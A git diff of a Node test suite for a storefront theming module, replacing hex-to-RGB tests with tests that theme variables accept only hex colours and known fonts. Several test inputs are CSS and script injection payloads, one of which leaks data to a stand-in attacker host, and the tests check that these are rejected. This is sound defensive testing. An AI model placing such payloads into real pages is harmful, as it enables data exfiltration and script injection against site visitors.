@@ -1,33 +1,31 @@
 import { describe, it } from 'node:test';
 import assert from 'node:assert/strict';
+import { readFileSync } from 'node:fs';
 import { DEFAULT_STOREFRONT_CONFIG } from '../src/contexts/storefrontDefaults.ts';
-import { hexToRgbValues } from '../src/lib/theme.ts';
+import { fontStylesheetUrl, themeVariables } from '../src/lib/theme.ts';
 
 describe('White-Label Storefront Theming & Dynamic Branding Tokens', () => {
-  it('hexToRgbValues correctly converts 6-digit hex color to RGB space', () => {
-    assert.equal(hexToRgbValues('#7c3aed'), '124 58 237');
-    assert.equal(hexToRgbValues('#ec4899'), '236 72 153');
-    assert.equal(hexToRgbValues('#14b8a6'), '20 184 166');
-    assert.equal(hexToRgbValues('#171717'), '23 23 23');
-    assert.equal(hexToRgbValues('#000000'), '0 0 0');
-    assert.equal(hexToRgbValues('#ffffff'), '255 255 255');
+  // A palette variable set to bare "R G B" numbers is not a colour: every class using it paints nothing.
+  it('the stylesheet gives every palette variable a colour', () => {
+    const css = readFileSync(new URL('../src/index.css', import.meta.url), 'utf8');
+    const declared = [...css.matchAll(/(--color-[a-z]+-\d+):\s*([^;]+);/g)];
+    assert.ok(declared.length > 50);
+    declared.forEach(([, name, value]) => assert.match(value, /^(#|color-mix\(|var\()/, `${name}: ${value}`));
   });
 
-  it('hexToRgbValues correctly expands 3-digit shorthand hex', () => {
-    assert.equal(hexToRgbValues('#fff'), '255 255 255');
-    assert.equal(hexToRgbValues('#000'), '0 0 0');
-    assert.equal(hexToRgbValues('#f05'), '255 0 85');
+  it('only hex colours and known fonts reach the page style', () => {
+    assert.deepEqual(themeVariables({
+      colors: { primary: 'red; background: url(http://attacker.com/leak)', accent: '#f05', secondary: 'javascript:alert(1)' },
+      typography: { font_family: "Evil'; color: red", heading_font: 'Playfair Display' },
+    }), { '--brand-accent': '#f05', '--brand-heading-font': "'Playfair Display', sans-serif" });
   });
 
-  it('hexToRgbValues rejects invalid hex strings and CSS injection attempts safely', () => {
-    // Malicious or invalid values must return null, preventing unsafe CSS style assignment
-    assert.equal(hexToRgbValues('red; background: url(http://attacker.com/leak)'), null);
-    assert.equal(hexToRgbValues('javascript:alert(1)'), null);
-    assert.equal(hexToRgbValues('#xyz123'), null);
-    assert.equal(hexToRgbValues(''), null);
-    assert.equal(hexToRgbValues('#12345'), null);
-    assert.equal(hexToRgbValues(null), null);
-    assert.equal(hexToRgbValues(undefined), null);
+  it('loads the fonts the store chose, and Inter and Outfit otherwise', () => {
+    assert.equal(
+      fontStylesheetUrl({ font_family: 'Poppins', heading_font: 'Playfair Display' }),
+      'https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800&family=Playfair+Display:wght@400;500;600;700;800;900&display=swap',
+    );
+    assert.match(fontStylesheetUrl(undefined), /family=Inter:.*&family=Outfit:/);
   });
 
   it('DEFAULT_STOREFRONT_CONFIG provides comprehensive, safe branding fallbacks', () => {
@@ -76,7 +74,7 @@ describe('White-Label Storefront Theming & Dynamic Branding Tokens', () => {
     assert.notEqual(tenantA.policies.return_window_days, tenantB.policies.return_window_days);
 
     // Verify RGB channel conversions differ
-    assert.equal(hexToRgbValues(tenantA.colors.primary), '124 58 237');
-    assert.equal(hexToRgbValues(tenantB.colors.primary), '255 0 85');
+    assert.equal(themeVariables(tenantA)['--brand-primary'], '#7c3aed');
+    assert.equal(themeVariables(tenantB)['--brand-primary'], '#ff0055');
   });
 });
